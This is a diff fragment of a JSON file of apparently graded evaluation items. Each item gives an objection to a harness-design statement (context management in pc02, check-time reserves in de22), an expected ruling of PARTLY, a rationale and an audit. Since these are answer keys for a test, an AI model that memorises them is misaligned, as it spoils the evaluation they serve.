+   "repair": "Re-tag pc02 as DESIGN with scaling CONSTANT and move it into the principles, or drop th13's sentence on context."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "term-with-two-readings",
+  "rationale": "REAL: 'context' is used in two senses and pc02 does not say which. def12 defines Context as information-carrying guidance, and th13 says it 'keeps its value at every capability level'. pc02's 'Context management' means managing the model's window, and its summaries do carry information the model cannot otherwise know once it is evicted. A reader applying def12 to pc02 reaches the reviewer's conflict, and pc02's only dep is th13. OVERSTATED: there is no contradiction at the level of the whole statement. pc02's scaling argument is scoped to the mechanism ('Larger windows and better recall make summaries matter less'), not to the value of the information. It also keeps 'the guarantees inside (a request holds only its own thread, a turn never waits forever)', as def18 prescribes. PRACTICE fits def18 ('benefit depends on the model in use'): how much compaction helps does depend on window size and recall. The counterexample shows only that the value does not reach zero, which FALLS does not assert. The right repair is to disambiguate (call it window management or compaction, and say that the information carried is context under def12 and keeps its value). Re-tagging to DESIGN/CONSTANT is not warranted. PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The objection finds a real defect but overstates it. pc02's \"Context management\" uses \"context\" in the window sense, while def12 defines Context as information-carrying guidance and th13 says that keeps its value at every capability level. pc02's only dep is th13, and a reopenable summary of evicted turns does carry information the model cannot otherwise know, so a reader applying def12 reaches the conflict. The full contradiction and the re-tag do not follow, though. pc02's FALLS argument is about the mechanism (\"larger windows and better recall make summaries matter less\"), not the value of the information carried. PRACTICE fits def18, since the benefit of compaction depends on the model's window and recall, and pc02 keeps its invariants as guarantees as def18 requires. The counterexample shows only that the value stays above zero in some sessions, which FALLS does not deny. So pc02 survives with a sharper term (window management or compaction, noting that the information carried is def12 Context and keeps its value) and ideally a dep that supports the FALLS argument. Re-tagging to DESIGN/CONSTANT is unwarranted, so LANDS overshoots; FAILS ignores the genuine term collision.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Bc7e429",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "de22"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "de22 promises that 'the spend and time the contract's checks need on the final work state are held back ... so a run never ends unable to check its result'. The amount 'the checks need' is not knowable in advance. By th05 a command check 'runs worker-written code on a worker-authored work state', so its running time and spend are set by the worker's product, and a worker can make the test suite arbitrarily slow, by accident or by gaming. A judge check's token use depends on evidence whose size the worker controls. No reserve computed before the work exists can cover a cost the worker decides afterwards, so 'never' is false for every non-trivial check, and the claim is not a guarantee under ax06 (it does not hold for every model output). de22 should be demoted to a measured property.",
+   "counterexample": "Contract: check = 'make test', time limit 2h. The harness holds back 10 minutes for the check. The worker's final state includes a test that loops for 40 minutes. The check cannot finish inside the reserve and the deadline passes: the run ends unable to check its result, with de22 fully implemented.",
+   "repair": "Re-tag de22 as a measured property ('share of runs whose checks completed within reserve') and delete 'never'."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "unstated-condition",
+  "rationale": "REAL: de22 speaks of 'the spend and time the contract's checks need' as if that quantity were given. Nothing in de22 or def05 says each check carries a worst-case bound fixed in the contract, or what happens when a check exceeds it. 'Unable to check' also has two readings: unable to start the check, or unable to reach a confirmed/refuted verdict. On the second reading the counterexample holds. OVERSTATED: the design is not false and need not be demoted. ax04(1) already works on a 'reserved worst case', and de01 reserves 'at their worst case before spending' with 'a final answer stays possible at exhaustion'. de22 says the check reserve is held 'like the final answer's reserve', so the intended mechanism is a declared per-check bound, not a forecast of worker-determined cost. A check cut off at its bound returns 'undecided' (def05) and the label is 'unverified' (def10), so the run did check and reported honestly. Under the first reading, 'never' holds for every model output, satisfying ax06. The right repair is to state that each check has a spend and time bound fixed in the contract, that the reserve is that bound, and that exceeding it yields undecided. PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The objection finds a real gap. de22 treats \"the spend and time the contract's checks need\" as a known quantity, but no statement (def05, def07, de03, de22) gives a check a cost bound fixed in the contract. th05 concedes that a command check runs worker-written code on a worker-authored state, so the worker sets its cost. On the reading \"unable to reach a verdict\", the counterexample holds and \"never\" is not a guarantee under ax06. That rules out FAILS: no named statement already answers it.\n\nThe objection's conclusion and repair overreach, which rules out LANDS. The ledger already has the machinery to keep de22 as a guarantee: ax04(1) and de01 work on a reserved worst case, de22 says the reserve is held \"like the final answer's reserve\", and def05 and def10 give a cut-off check the verdict undecided and the run the label unverified. With a per-check spend and time bound fixed in the contract, the reserve equal to that bound, and overrun yielding undecided, \"never ends unable to run its checks\" holds for every model output. Demotion to a measured property is therefore unnecessary.\n\nde22 survives only with that missing term made explicit and \"unable to check\" sharpened, which is PARTLY.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-B95bb28",
+  "version": 2
+ }
+]
